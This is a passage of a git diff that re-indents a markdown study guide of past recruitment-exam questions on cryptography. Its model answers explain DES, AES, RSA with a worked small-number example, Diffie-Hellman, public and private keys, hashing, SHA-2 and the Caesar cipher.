 | **(iv) Diffie-Hellman** | **Asymmetric KEY EXCHANGE protocol** | Diffie and Hellman, 1976 — the first public-key idea published. Lets two parties agree a shared secret over an insecure channel. Security rests on the **discrete logarithm** problem. It does **not** encrypt data at all |
 
-    The three families, so the four can be placed
+   The three families, so the four can be placed
 
 | Family | What it does | Keys | Examples |
 |---|---|---|---|
@@ -1734,37 +1734,37 @@ Answer: DES (Data Encryption Standard) is a symmetric block cipher adopted in 19
 | **Symmetric** | fast bulk encryption | one shared secret key | AES, DES, 3DES, ChaCha20 |
 | **Asymmetric** | encryption, signatures, key exchange | a public/private pair | RSA, ECC, Diffie-Hellman, DSA |
 
-    Distinctions that earn the marks
-    - **MD5 is not encryption.** There is no key and no way back. Calling it "MD5 encryption" is the most common error in this topic.
-    - **Diffie-Hellman is not an encryption algorithm.** It only establishes a shared secret; a symmetric cipher such as AES then does the actual encrypting. In TLS, DH agrees the key and AES encrypts the traffic.
-    - **RSA can both encrypt and sign**; Diffie-Hellman can do neither — only key agreement.
-    - **AES replaced DES** because DES's 56-bit key became brute-forceable.
+   Distinctions that earn the marks
+   - **MD5 is not encryption.** There is no key and no way back. Calling it "MD5 encryption" is the most common error in this topic.
+   - **Diffie-Hellman is not an encryption algorithm.** It only establishes a shared secret; a symmetric cipher such as AES then does the actual encrypting. In TLS, DH agrees the key and AES encrypts the traffic.
+   - **RSA can both encrypt and sign**; Diffie-Hellman can do neither — only key agreement.
+   - **AES replaced DES** because DES's 56-bit key became brute-forceable.
 
-    Points to note
-    - Real systems use all three together. TLS: **Diffie-Hellman** agrees a session key, **RSA or ECDSA** authenticates the server through its certificate, **AES** encrypts the data, and **SHA-256** protects integrity.
+   Points to note
+   - Real systems use all three together. TLS: **Diffie-Hellman** agrees a session key, **RSA or ECDSA** authenticates the server through its certificate, **AES** encrypts the data, and **SHA-256** protects integrity.
 
 15. **What is symmetric and Asymmetric key explain with example?** *[Mongla Port Authority Assistant Programmer 2023 compact it 573 (ET: N/A)]*
 
 Answer:
 
-    Symmetric key
-    - A single secret key shared by both parties, used for both encryption and decryption.
-    - Analogy: a door lock where both people have identical copies of the same key.
-    - Example: a ZIP file protected with the password `bank123`. Anyone with that same password can open it. AES and DES work this way.
+   Symmetric key
+   - A single secret key shared by both parties, used for both encryption and decryption.
+   - Analogy: a door lock where both people have identical copies of the same key.
+   - Example: a ZIP file protected with the password `bank123`. Anyone with that same password can open it. AES and DES work this way.
 
-    Asymmetric key
-    - A pair of keys — a public key distributed openly, and a private key kept secret by the owner.
-    - Analogy: a letterbox. Anyone can drop a letter in through the public slot, but only the owner's key opens it to take letters out.
-    - Example: Bob publishes his public key on his website. Anyone can encrypt a message to him with it, but only Bob's private key can decrypt it. RSA and ECC work this way.
+   Asymmetric key
+   - A pair of keys — a public key distributed openly, and a private key kept secret by the owner.
+   - Analogy: a letterbox. Anyone can drop a letter in through the public slot, but only the owner's key opens it to take letters out.
+   - Example: Bob publishes his public key on his website. Anyone can encrypt a message to him with it, but only Bob's private key can decrypt it. RSA and ECC work this way.
 
-    | Point | Symmetric key | Asymmetric key |
-    |---|---|---|
-    | Number of keys | One, shared | Two, a linked pair |
-    | Speed | Fast | Slow |
-    | Key sharing | Must be shared secretly | Public key is shared openly |
-    | Keys for 100 users | 4,950 | 200 |
-    | Digital signatures | Not possible | Possible |
-    | Algorithms | AES, DES, 3DES, Blowfish | RSA, ECC, Diffie-Hellman |
+   | Point | Symmetric key | Asymmetric key |
+   |---|---|---|
+   | Number of keys | One, shared | Two, a linked pair |
+   | Speed | Fast | Slow |
+   | Key sharing | Must be shared secretly | Public key is shared openly |
+   | Keys for 100 users | 4,950 | 200 |
+   | Digital signatures | Not possible | Possible |
+   | Algorithms | AES, DES, 3DES, Blowfish | RSA, ECC, Diffie-Hellman |
 
    Key pairs explained
    ![A single shared key in symmetric encryption against the public/private key pair of asymmetric encryption](images/symmetric-vs-asymmetric-gfg.webp)
@@ -1775,33 +1775,33 @@ Answer:
 
 Answer: RSA is an asymmetric encryption algorithm developed by Rivest, Shamir and Adleman in 1977. Its security rests on the fact that multiplying two large primes is easy, but factoring the product back into those primes is computationally infeasible.
 
-    Key generation
-    - Step 1 — choose two large distinct prime numbers `p` and `q`.
-    - Step 2 — compute `n = p × q`. This `n` is the modulus and is part of both keys.
-    - Step 3 — compute Euler's totient `φ(n) = (p−1)(q−1)`.
-    - Step 4 — choose `e` such that `1 < e < φ(n)` and `gcd(e, φ(n)) = 1`. Commonly `e = 65537`.
-    - Step 5 — compute `d` such that `(d × e) mod φ(n) = 1`, that is `d` is the modular inverse of `e`.
-    - Public key = (e, n), Private key = (d, n).
+   Key generation
+   - Step 1 — choose two large distinct prime numbers `p` and `q`.
+   - Step 2 — compute `n = p × q`. This `n` is the modulus and is part of both keys.
+   - Step 3 — compute Euler's totient `φ(n) = (p−1)(q−1)`.
+   - Step 4 — choose `e` such that `1 < e < φ(n)` and `gcd(e, φ(n)) = 1`. Commonly `e = 65537`.
+   - Step 5 — compute `d` such that `(d × e) mod φ(n) = 1`, that is `d` is the modular inverse of `e`.
+   - Public key = (e, n), Private key = (d, n).
 
-    Encryption and decryption
-    - Encrypt: `C = Mᵉ mod n`
-    - Decrypt: `M = Cᵈ mod n`
+   Encryption and decryption
+   - Encrypt: `C = Mᵉ mod n`
+   - Decrypt: `M = Cᵈ mod n`
 
-    Worked example with small numbers
-    - Let `p = 3`, `q = 11` → `n = 33`, `φ(n) = 2 × 10 = 20`
-    - Choose `e = 7` (since `gcd(7, 20) = 1`)
-    - Find `d` such that `7d mod 20 = 1` → `d = 3` (because `21 mod 20 = 1`)
-    - Public key `(7, 33)`, private key `(3, 33)`
-    - Encrypt message `M = 5`: `C = 5⁷ mod 33 = 78125 mod 33 = 14`
-    - Decrypt: `M = 14³ mod 33 = 2744 mod 33 = 5` ✓
+   Worked example with small numbers
+   - Let `p = 3`, `q = 11` → `n = 33`, `φ(n) = 2 × 10 = 20`
+   - Choose `e = 7` (since `gcd(7, 20) = 1`)
+   - Find `d` such that `7d mod 20 = 1` → `d = 3` (because `21 mod 20 = 1`)
+   - Public key `(7, 33)`, private key `(3, 33)`
+   - Encrypt message `M = 5`: `C = 5⁷ mod 33 = 78125 mod 33 = 14`
+   - Decrypt: `M = 14³ mod 33 = 2744 mod 33 = 5` ✓
 
-    Uses
-    - Encrypting small data, exchanging symmetric session keys in TLS, digital signatures, and SSL certificates.
+   Uses
+   - Encrypting small data, exchanging symmetric session keys in TLS, digital signatures, and SSL certificates.
 
-    Limitations
-    - Very slow compared with AES, so it is never used for bulk data.
-    - Needs large keys (2048 bits minimum, 4096 preferred).
-    - Threatened by quantum computing — Shor's algorithm can factor large numbers efficiently, which is driving the move to post-quantum cryptography.
+   Limitations
+   - Very slow compared with AES, so it is never used for bulk data.
+   - Needs large keys (2048 bits minimum, 4096 preferred).
+   - Threatened by quantum computing — Shor's algorithm can factor large numbers efficiently, which is driving the move to post-quantum cryptography.
 
    RSA step by step
    ![A worked RSA example showing the choice of two primes, the computation of n and the totient, the public exponent e, the private exponent d, and the encryption and decryption of a message](images/rsa-example-gfg.webp)
@@ -1812,33 +1812,33 @@ Answer: RSA is an asymmetric encryption algorithm developed by Rivest, Shamir an
 
 Answer: In asymmetric cryptography every user has a mathematically linked PAIR of keys.
 
-    Public key
-    - Distributed openly to anyone. It can be published on a website or in a directory.
-    - Used to ENCRYPT a message being sent to the owner, and to VERIFY a signature made by the owner.
+   Public key
+   - Distributed openly to anyone. It can be published on a website or in a directory.
+   - Used to ENCRYPT a message being sent to the owner, and to VERIFY a signature made by the owner.
 
-    Private key
-    - Kept absolutely secret by the owner and never shared.
-    - Used to DECRYPT messages sent to the owner, and to CREATE a digital signature.
+   Private key
+   - Kept absolutely secret by the owner and never shared.
+   - Used to DECRYPT messages sent to the owner, and to CREATE a digital signature.
 
-    | Operation | Key used |
-    |---|---|
-    | Encrypt a message to Bob | Bob's PUBLIC key |
-    | Decrypt that message | Bob's PRIVATE key |
-    | Sign a document | Sender's PRIVATE key |
-    | Verify that signature | Sender's PUBLIC key |
+   | Operation | Key used |
+   |---|---|
+   | Encrypt a message to Bob | Bob's PUBLIC key |
+   | Decrypt that message | Bob's PRIVATE key |
+   | Sign a document | Sender's PRIVATE key |
+   | Verify that signature | Sender's PUBLIC key |
 
-    Example — sending a confidential message
-    - Karim wants to send a secret message to Rahim.
-    - Rahim's public key is published on the company website, so Karim downloads it.
-    - Karim encrypts the message with Rahim's public key and sends it.
-    - Only Rahim's private key can decrypt it. Even Karim cannot decrypt it after sending.
+   Example — sending a confidential message
+   - Karim wants to send a secret message to Rahim.
+   - Rahim's public key is published on the company website, so Karim downloads it.
+   - Karim encrypts the message with Rahim's public key and sends it.
+   - Only Rahim's private key can decrypt it. Even Karim cannot decrypt it after sending.
 
-    Example — signing a document
-    - Rahim signs a contract with his own private key.
-    - Anyone can verify it with Rahim's public key, which proves the document came from Rahim and has not been altered.
-    - Rahim cannot later deny signing it, because only he holds that private key — this is non-repudiation.
+   Example — signing a document
+   - Rahim signs a contract with his own private key.
+   - Anyone can verify it with Rahim's public key, which proves the document came from Rahim and has not been altered.
+   - Rahim cannot later deny signing it, because only he holds that private key — this is non-repudiation.
 
-    - Analogy: a letterbox. The public key is the open slot — anyone can post a letter in. The private key is the key to the box — only the owner can take letters out.
+   - Analogy: a letterbox. The public key is the open slot — anyone can post a letter in. The private key is the key to the box — only the owner can take letters out.
 
    দুটি চাবির ভূমিকা
    ![Public key encryption with the sender using the receiver's public key and the receiver using their own private key](images/public-key-encryption-gfg.jpg)
@@ -1849,23 +1849,23 @@ Answer: In asymmetric cryptography every user has a mathematically linked PAIR o
 
 Answer:
 
-    | Point | Plaintext | Ciphertext |
-    |---|---|---|
-    | Meaning | The original readable message | The encrypted, unreadable form |
-    | Readability | Human readable and understandable | Meaningless without the key |
-    | Stage | Input to encryption, output of decryption | Output of encryption, input to decryption |
-    | Security | Not secure — anyone who sees it understands it | Secure — useless without the key |
-    | Transmission | Should never be sent over an insecure network | Safe to send over a public network |
-    | Also called | Cleartext | Cryptogram, encrypted text |
-    | Example | `HELLO` | `KHOOR` (Caesar shift 3) or `X8#kL2p@` (AES) |
+   | Point | Plaintext | Ciphertext |
+   |---|---|---|
+   | Meaning | The original readable message | The encrypted, unreadable form |
+   | Readability | Human readable and understandable | Meaningless without the key |
+   | Stage | Input to encryption, output of decryption | Output of encryption, input to decryption |
+   | Security | Not secure — anyone who sees it understands it | Secure — useless without the key |
+   | Transmission | Should never be sent over an insecure network | Safe to send over a public network |
+   | Also called | Cleartext | Cryptogram, encrypted text |
+   | Example | `HELLO` | `KHOOR` (Caesar shift 3) or `X8#kL2p@` (AES) |
 
-    Relationship
-    ```
-    Plaintext  --[Encryption + Key]-->  Ciphertext
-    Ciphertext --[Decryption + Key]-->  Plaintext
-    ```
+   Relationship
+   ```
+   Plaintext  --[Encryption + Key]-->  Ciphertext
+   Ciphertext --[Decryption + Key]-->  Plaintext
+   ```
 
-    - The whole purpose of cryptography is to keep data as ciphertext whenever it is exposed — travelling over a network or stored on a disk — and convert it to plaintext only inside the trusted endpoint that is authorised to read it.
+   - The whole purpose of cryptography is to keep data as ciphertext whenever it is exposed — travelling over a network or stored on a disk — and convert it to plaintext only inside the trusted endpoint that is authorised to read it.
 
 19. **Explain the operational difference between Hashing and Encryption. [SO IT 25-07-2026]** *[DESCO Assistant Engineer (CSE) 10.09.2022 compact it 701 (ET: BUET)], [BKSP Assistant Programmer 03.12.2022 compact it 730 (ET: N/A)]*
 
@@ -1900,33 +1900,33 @@ Answer: The core difference is reversibility. Encryption is a TWO-WAY process de
 
 Answer:
 
-    SHA-256 and SHA-512
-    - Both belong to the SHA-2 (Secure Hash Algorithm 2) family, designed by the NSA and published by NIST in 2001.
-    - SHA-256 produces a 256-bit (32-byte) digest, written as 64 hexadecimal characters. It processes 512-bit blocks in 64 rounds using 32-bit words.
-    - SHA-512 produces a 512-bit (64-byte) digest, 128 hexadecimal characters. It processes 1024-bit blocks in 80 rounds using 64-bit words.
-    - SHA-512 is actually FASTER than SHA-256 on 64-bit processors, because it works with 64-bit words natively.
+   SHA-256 and SHA-512
+   - Both belong to the SHA-2 (Secure Hash Algorithm 2) family, designed by the NSA and published by NIST in 2001.
+   - SHA-256 produces a 256-bit (32-byte) digest, written as 64 hexadecimal characters. It processes 512-bit blocks in 64 rounds using 32-bit words.
+   - SHA-512 produces a 512-bit (64-byte) digest, 128 hexadecimal characters. It processes 1024-bit blocks in 80 rounds using 64-bit words.
+   - SHA-512 is actually FASTER than SHA-256 on 64-bit processors, because it works with 64-bit words natively.
 
-    Uses in network security
-    - Password storage (combined with a salt), digital signatures and certificates, TLS handshake integrity, file and software integrity verification, HMAC message authentication, blockchain block hashing (Bitcoin uses SHA-256), and forensic evidence integrity.
+   Uses in network security
+   - Password storage (combined with a salt), digital signatures and certificates, TLS handshake integrity, file and software integrity verification, HMAC message authentication, blockchain block hashing (Bitcoin uses SHA-256), and forensic evidence integrity.
 
-    Avalanche effect
-    - The property that a SMALL change in the input produces a COMPLETELY DIFFERENT output — statistically, changing one input bit should flip about half the output bits.
+   Avalanche effect
+   - The property that a SMALL change in the input produces a COMPLETELY DIFFERENT output — statistically, changing one input bit should flip about half the output bits.
 
-    Example
-    ```
-    SHA-256("hello") = 2cf24dba5fb0a30e26e83b2ac5b9e29e1b161e5c1fa7425e73043362938b9824
-    SHA-256("hellp") = a4b7d... (entirely different, though only one letter changed)
-    ```
+   Example
+   ```
+   SHA-256("hello") = 2cf24dba5fb0a30e26e83b2ac5b9e29e1b161e5c1fa7425e73043362938b9824
+   SHA-256("hellp") = a4b7d... (entirely different, though only one letter changed)
+   ```
 
-    Is it desirable? — Highly DESIRABLE. It is an essential property of any secure hash function.
+   Is it desirable? — Highly DESIRABLE. It is an essential property of any secure hash function.
 
-    Why it is desirable
-    - Prevents inference — an attacker cannot learn anything about the input by observing how the output changes.
-    - Makes tampering detectable — altering a single character of a document changes the hash completely, so the change cannot be hidden.
-    - Defeats partial matching — an attacker cannot get "closer" to the right answer by guessing, because near-misses produce entirely unrelated outputs.
-    - Supports collision resistance — it is what makes finding two inputs with the same hash infeasible.
+   Why it is desirable
+   - Prevents inference — an attacker cannot learn anything about the input by observing how the output changes.
+   - Makes tampering detectable — altering a single character of a document changes the hash completely, so the change cannot be hidden.
+   - Defeats partial matching — an attacker cannot get "closer" to the right answer by guessing, because near-misses produce entirely unrelated outputs.
+   - Supports collision resistance — it is what makes finding two inputs with the same hash infeasible.
 
-    - Without the avalanche effect, similar passwords would produce similar hashes, and an attacker could work towards the correct value incrementally. A hash function lacking it would be worthless for security.
+   - Without the avalanche effect, similar passwords would produce similar hashes, and an attacker could work towards the correct value incrementally. A hash function lacking it would be worthless for security.
 
    Why one bit matters
    ![A hash function turning an arbitrary input into a fixed-length digest](images/hash-function-gfg.webp)
@@ -1937,36 +1937,36 @@ Answer:
 
 Answer:
 
-    Secret key encryption (symmetric)
-    - One shared secret key is used for both encryption and decryption, so both parties must hold the same key.
-    - Process: `C = E(P, K)` to encrypt, `P = D(C, K)` to decrypt, with the same `K`.
-    - Strengths: very fast, low computational load, suitable for encrypting large files and network streams.
-    - Weaknesses: the key must be delivered to the other party over a secure channel, which is the classic key distribution problem. Key count grows as `n(n−1)/2`.
-    - Algorithms: AES, DES, 3DES, Blowfish.
+   Secret key encryption (symmetric)
+   - One shared secret key is used for both encryption and decryption, so both parties must hold the same key.
+   - Process: `C = E(P, K)` to encrypt, `P = D(C, K)` to decrypt, with the same `K`.
+   - Strengths: very fast, low computational load, suitable for encrypting large files and network streams.
+   - Weaknesses: the key must be delivered to the other party over a secure channel, which is the classic key distribution problem. Key count grows as `n(n−1)/2`.
+   - Algorithms: AES, DES, 3DES, Blowfish.
 
-    Public key encryption (asymmetric)
-    - A mathematically linked key pair. The public key is published; the private key is kept secret.
-    - Process: encrypt with the receiver's public key, decrypt with the receiver's private key.
-    - Strengths: no prior secret sharing, supports digital signatures and non-repudiation, key count is only `2n`.
-    - Weaknesses: much slower, requires larger keys, needs a PKI and trusted Certificate Authority.
-    - Algorithms: RSA, ECC, Diffie-Hellman, DSA.
+   Public key encryption (asymmetric)
+   - A mathematically linked key pair. The public key is published; the private key is kept secret.
+   - Process: encrypt with the receiver's public key, decrypt with the receiver's private key.
+   - Strengths: no prior secret sharing, supports digital signatures and non-repudiation, key count is only `2n`.
+   - Weaknesses: much slower, requires larger keys, needs a PKI and trusted Certificate Authority.
+   - Algorithms: RSA, ECC, Diffie-Hellman, DSA.
 
-    Combined use
-    ```
-    HYBRID CRYPTOGRAPHY - how TLS, PGP and almost every real system works
+   Combined use
+   ```
+   HYBRID CRYPTOGRAPHY - how TLS, PGP and almost every real system works
 
-      ASYMMETRIC (slow, but solves key distribution)
-         used ONCE, to exchange a random session key
-                        |
-                        v
-      SYMMETRIC (fast, but needs a shared key)
-         used for ALL the actual data, with that session key
+     ASYMMETRIC (slow, but solves key distribution)
+        used ONCE, to exchange a random session key
+                       |
+                       v
+     SYMMETRIC (fast, but needs a shared key)
+        used for ALL the actual data, with that session key
 
-    Why both: asymmetric is roughly 1000x slower than symmetric, so it would
-    be far too slow for bulk data. Symmetric alone cannot solve the problem of
-    getting the key to the other side safely. Each covers the other's weakness.
-    ```
-    - This hybrid model is used by TLS, SSH, PGP and virtually every secure protocol, because it gets the security properties of public key cryptography at the speed of secret key cryptography.
+   Why both: asymmetric is roughly 1000x slower than symmetric, so it would
+   be far too slow for bulk data. Symmetric alone cannot solve the problem of
+   getting the key to the other side safely. Each covers the other's weakness.
+   ```
+   - This hybrid model is used by TLS, SSH, PGP and virtually every secure protocol, because it gets the security properties of public key cryptography at the speed of secret key cryptography.
 
    Secret key and public key
    ![A shared secret key in symmetric encryption beside the public and private key pair of asymmetric encryption](images/symmetric-vs-asymmetric-gfg.webp)
@@ -2002,36 +2002,36 @@ Answer:
 | ChaCha20 | stream | modern, fast in software, used in TLS beside AES |
 | IDEA | block | used in early PGP |
 
-    What "symmetric" means, and its one weakness
-    - **The same key encrypts and decrypts**, so both parties must already share that key.
-    - Strength: very fast, ideal for bulk data.
-    - Weakness: **key distribution**. Getting the shared key to the other side safely is the whole problem — and it is the problem asymmetric cryptography was invented to solve. Real systems therefore use **both**: asymmetric to deliver the session key, symmetric to encrypt the data.
+   What "symmetric" means, and its one weakness
+   - **The same key encrypts and decrypts**, so both parties must already share that key.
+   - Strength: very fast, ideal for bulk data.
+   - Weakness: **key distribution**. Getting the shared key to the other side safely is the whole problem — and it is the problem asymmetric cryptography was invented to solve. Real systems therefore use **both**: asymmetric to deliver the session key, symmetric to encrypt the data.
 
-    Points to note
-    - If only two names are wanted, **AES and DES** are the safest answer. Add one line each — "AES, the current 128/192/256-bit standard" and "DES, the obsolete 56-bit one" — to show you know why one replaced the other.
+   Points to note
+   - If only two names are wanted, **AES and DES** are the safest answer. Add one line each — "AES, the current 128/192/256-bit standard" and "DES, the obsolete 56-bit one" — to show you know why one replaced the other.
 
 23. **(ii) Symmetric Key Encryption and Asymmetric Key Encryption ব্যাখ্যা করুন।** *[BPSC Assistant Programmer (Ministry of Commerce) 2021 compact it 790 (ET: N/A)]*
 
 Answer:
 
-    Symmetric key encryption
-    - A single secret key performs both encryption and decryption. Both sender and receiver must possess the same key.
-    - Working: `Ciphertext = E(Plaintext, K)` and `Plaintext = D(Ciphertext, K)`, with the same `K` in both.
-    - Advantages: very fast, low computational cost, ideal for large volumes of data.
-    - Disadvantages: the key must be shared securely beforehand, and `n(n−1)/2` keys are needed for `n` users.
-    - Algorithms: AES (current standard), DES, 3DES, Blowfish, RC4.
+   Symmetric key encryption
+   - A single secret key performs both encryption and decryption. Both sender and receiver must possess the same key.
+   - Working: `Ciphertext = E(Plaintext, K)` and `Plaintext = D(Ciphertext, K)`, with the same `K` in both.
+   - Advantages: very fast, low computational cost, ideal for large volumes of data.
+   - Disadvantages: the key must be shared securely beforehand, and `n(n−1)/2` keys are needed for `n` users.
+   - Algorithms: AES (current standard), DES, 3DES, Blowfish, RC4.
 
-    Asymmetric key encryption
-    - A mathematically linked pair of keys: a public key that is published, and a private key kept secret.
-    - Working: `Ciphertext = E(Plaintext, Public key)` and `Plaintext = D(Ciphertext, Private key)`.
-    - Advantages: no secret needs to be shared in advance, supports digital signatures and non-repudiation, needs only `2n` keys for `n` users.
-    - Disadvantages: 100-1000 times slower, requires much larger keys, and needs a PKI with a trusted Certificate Authority.
-    - Algorithms: RSA, ECC, Diffie-Hellman, DSA.
+   Asymmetric key encryption
+   - A mathematically linked pair of keys: a public key that is published, and a private key kept secret.
+   - Working: `Ciphertext = E(Plaintext, Public key)` and `Plaintext = D(Ciphertext, Private key)`.
+   - Advantages: no secret needs to be shared in advance, supports digital signatures and non-repudiation, needs only `2n` keys for `n` users.
+   - Disadvantages: 100-1000 times slower, requires much larger keys, and needs a PKI with a trusted Certificate Authority.
+   - Algorithms: RSA, ECC, Diffie-Hellman, DSA.
 
-    How they are combined in practice — hybrid encryption
-    - Asymmetric encryption exchanges a random symmetric session key.
-    - Symmetric encryption then protects the actual data with that key.
-    - This is exactly how HTTPS, SSH and PGP work, taking the key-distribution benefit of one and the speed of the other.
+   How they are combined in practice — hybrid encryption
+   - Asymmetric encryption exchanges a random symmetric session key.
+   - Symmetric encryption then protects the actual data with that key.
+   - This is exactly how HTTPS, SSH and PGP work, taking the key-distribution benefit of one and the speed of the other.
 
    দুই ধরনের এনক্রিপশন
    ![Symmetric encryption with one shared key beside asymmetric encryption with a public and private key pair](images/symmetric-vs-asymmetric-gfg.webp)
@@ -2075,36 +2075,36 @@ Answer:
 | Problem it has | how to deliver the key safely | slow for bulk data |
 | Examples | AES, DES, 3DES | RSA, ECC |
 
-    What encryption is for
-    - **Confidentiality** — data intercepted on the network or stolen from a disk is unreadable without the key.
-    - **Data in transit**: HTTPS, TLS, VPN, SSH.
-    - **Data at rest**: full-disk encryption, database and backup encryption.
-    - Note that encryption alone gives confidentiality only. **Integrity** needs a hash or a MAC, and **authentication** needs a signature or a certificate.
+   What encryption is for
+   - **Confidentiality** — data intercepted on the network or stolen from a disk is unreadable without the key.
+   - **Data in transit**: HTTPS, TLS, VPN, SSH.
+   - **Data at rest**: full-disk encryption, database and backup encryption.
+   - Note that encryption alone gives confidentiality only. **Integrity** needs a hash or a MAC, and **authentication** needs a signature or a certificate.
 
-    Points to note
-    - Encryption is **two-way** (reversible with the key); hashing is **one-way** (no key, no way back). Do not mix them.
-    - **Encoding** (Base64) is neither — it has no key and protects nothing. It only changes the representation.
+   Points to note
+   - Encryption is **two-way** (reversible with the key); hashing is **one-way** (no key, no way back). Do not mix them.
+   - **Encoding** (Base64) is neither — it has no key and protects nothing. It only changes the representation.
 
 25. **Difference between private key and public key.** *[BCC CA Monitoring System Project 2021 compact it 829 (ET: N/A)]*
 
 Answer:
 
-    | Point | Private Key | Public Key |
-    |---|---|---|
-    | Distribution | Kept absolutely secret by the owner | Distributed openly to anyone |
-    | Who holds it | Only the owner | Everyone |
-    | Used to | Decrypt received messages, and CREATE digital signatures | Encrypt messages to the owner, and VERIFY the owner's signatures |
-    | If exposed | Total compromise — security is lost | No harm — it is meant to be public |
-    | Storage | In a secure keystore, HSM or smart card | In a certificate, directory or website |
-    | Generated | As a mathematically linked pair, together | As a mathematically linked pair, together |
-    | Also called | Secret key | — |
+   | Point | Private Key | Public Key |
+   |---|---|---|
+   | Distribution | Kept absolutely secret by the owner | Distributed openly to anyone |
+   | Who holds it | Only the owner | Everyone |
+   | Used to | Decrypt received messages, and CREATE digital signatures | Encrypt messages to the owner, and VERIFY the owner's signatures |
+   | If exposed | Total compromise — security is lost | No harm — it is meant to be public |
+   | Storage | In a secure keystore, HSM or smart card | In a certificate, directory or website |
+   | Generated | As a mathematically linked pair, together | As a mathematically linked pair, together |
+   | Also called | Secret key | — |
 
-    Rules to remember
-    - Encrypt with the RECEIVER'S PUBLIC key → decrypt with the RECEIVER'S PRIVATE key. (Confidentiality)
-    - Sign with the SENDER'S PRIVATE key → verify with the SENDER'S PUBLIC key. (Authentication)
+   Rules to remember
+   - Encrypt with the RECEIVER'S PUBLIC key → decrypt with the RECEIVER'S PRIVATE key. (Confidentiality)
+   - Sign with the SENDER'S PRIVATE key → verify with the SENDER'S PUBLIC key. (Authentication)
 
-    - Note the direction reverses between encryption and signing, which is the point students most often confuse.
-    - The pair is generated together and is mathematically linked, but deriving the private key from the public key is computationally infeasible — that is the entire basis of public-key cryptography.
+   - Note the direction reverses between encryption and signing, which is the point students most often confuse.
+   - The pair is generated together and is mathematically linked, but deriving the private key from the public key is computationally infeasible — that is the entire basis of public-key cryptography.
 
    কোন চাবি কোন কাজে
    ![The public and private key pair of asymmetric encryption contrasted with a single symmetric key](images/symmetric-vs-asymmetric-gfg.webp)
@@ -2115,50 +2115,50 @@ Answer:
 
 Answer: The Caesar cipher replaces each letter by another letter a fixed number of positions along the alphabet, wrapping around at Z.
 
-    Letter-to-number mapping
-    - `A = 0, B = 1, C = 2, ... Z = 25`
+   Letter-to-number mapping
+   - `A = 0, B = 1, C = 2, ... Z = 25`
 
-    Encryption formula
-    ```
-    C = (P + K) mod 26
-    ```
-    - `P` is the numeric value of the plaintext letter, `K` is the key, `C` is the numeric value of the ciphertext letter.
+   Encryption formula
+   ```
+   C = (P + K) mod 26
+   ```
+   - `P` is the numeric value of the plaintext letter, `K` is the key, `C` is the numeric value of the ciphertext letter.
 
-    Decryption formula
-    ```
-    P = (C − K + 26) mod 26
-    ```
-    - Adding 26 before the modulo keeps the result non-negative in languages where `%` can return a negative value.
+   Decryption formula
+   ```
+   P = (C − K + 26) mod 26
+   ```
+   - Adding 26 before the modulo keeps the result non-negative in languages where `%` can return a negative value.
 
-    Worked example — encrypt `HELLO` with `K = 3`
+   Worked example — encrypt `HELLO` with `K = 3`
 
-    | Letter | P | (P + 3) mod 26 | C | Cipher letter |
-    |---|---|---|---|---|
-    | H | 7 | 10 | 10 | K |
-    | E | 4 | 7 | 7 | H |
-    | L | 11 | 14 | 14 | O |
-    | L | 11 | 14 | 14 | O |
-    | O | 14 | 17 | 17 | R |
+   | Letter | P | (P + 3) mod 26 | C | Cipher letter |
+   |---|---|---|---|---|
+   | H | 7 | 10 | 10 | K |
+   | E | 4 | 7 | 7 | H |
+   | L | 11 | 14 | 14 | O |
+   | L | 11 | 14 | 14 | O |
+   | O | 14 | 17 | 17 | R |
 
-    - Ciphertext: KHOOR
+   - Ciphertext: KHOOR
 
-    Decrypting `KHOOR` with `K = 3`
+   Decrypting `KHOOR` with `K = 3`
 
-    | Letter | C | (C − 3 + 26) mod 26 | P | Plain letter |
-    |---|---|---|---|---|
-    | K | 10 | 7 | 7 | H |
-    | H | 7 | 4 | 4 | E |
-    | O | 14 | 11 | 11 | L |
-    | O | 14 | 11 | 11 | L |
-    | R | 17 | 14 | 14 | O |
+   | Letter | C | (C − 3 + 26) mod 26 | P | Plain letter |
+   |---|---|---|---|---|
+   | K | 10 | 7 | 7 | H |
+   | H | 7 | 4 | 4 | E |
+   | O | 14 | 11 | 11 | L |
+   | O | 14 | 11 | 11 | L |
+   | R | 17 | 14 | 14 | O |
 
-    - Plaintext: HELLO ✓
+   - Plaintext: HELLO ✓
 
-    Wrap-around example
-    - `Z` with `K = 3`: `(25 + 3) mod 26 = 28 mod 26 = 2` → `C`. The `mod 26` is what makes the alphabet circular.
+   Wrap-around example
+   - `Z` with `K = 3`: `(25 + 3) mod 26 = 28 mod 26 = 2` → `C`. The `mod 26` is what makes the alphabet circular.
 
-    Weakness
-    - Only 25 possible keys, so it is broken instantly by brute force. It is also trivially broken by frequency analysis, since the letter distribution of the plaintext is preserved. It has no practical security value today and is taught only to illustrate substitution.
+   Weakness
+   - Only 25 possible keys, so it is broken instantly by brute force. It is also trivially broken by frequency analysis, since the letter distribution of the plaintext is preserved. It has no practical security value today and is taught only to illustrate substitution.
 
    A shift cipher, drawn
    ![The Caesar cipher: each letter of the plaintext is replaced by the letter a fixed number of positions further along the alphabet, wrapping round at the end](images/caesar-cipher-gfg.png)
@@ -2169,44 +2169,44 @@ Answer: The Caesar cipher replaces each letter by another letter a fixed number 
 
 Answer: Public key cryptography works by giving every user a mathematically linked PAIR of keys, where what one key does only the other can undo.
 
-    Key generation
-    - Large prime numbers or elliptic curve points are used to generate a public key and a private key together.
-    - Deriving the private key from the public key is computationally infeasible — this asymmetry is the entire foundation.
+   Key generation
+   - Large prime numbers or elliptic curve points are used to generate a public key and a private key together.
+   - Deriving the private key from the public key is computationally infeasible — this asymmetry is the entire foundation.
 
-    For confidentiality
-    ```
-    1. The sender fetches the RECEIVER'S PUBLIC KEY
-          Sender  <---- public key ----  public directory / certificate
+   For confidentiality
+   ```
+   1. The sender fetches the RECEIVER'S PUBLIC KEY
+         Sender  <---- public key ----  public directory / certificate
 
-    2. The sender encrypts with that public key
-          plaintext --[ encrypt with receiver's PUBLIC key ]--> ciphertext
+   2. The sender encrypts with that public key
+         plaintext --[ encrypt with receiver's PUBLIC key ]--> ciphertext
 
-    3. The ciphertext travels over the open network
-          anyone who copies it sees only unreadable bytes
+   3. The ciphertext travels over the open network
+         anyone who copies it sees only unreadable bytes
 
-    4. Only the receiver can open it
-          ciphertext --[ decrypt with receiver's PRIVATE key ]--> plaintext
+   4. Only the receiver can open it
+         ciphertext --[ decrypt with receiver's PRIVATE key ]--> plaintext
 
-    The key pair:
-      PUBLIC key  - published to everyone, used to LOCK
-      PRIVATE key - never leaves the owner, used to UNLOCK
-      Knowing the public key does not reveal the private key, because
-      recovering it would require factoring a very large number (RSA) or
-      solving the discrete logarithm problem (ECC).
-    ```
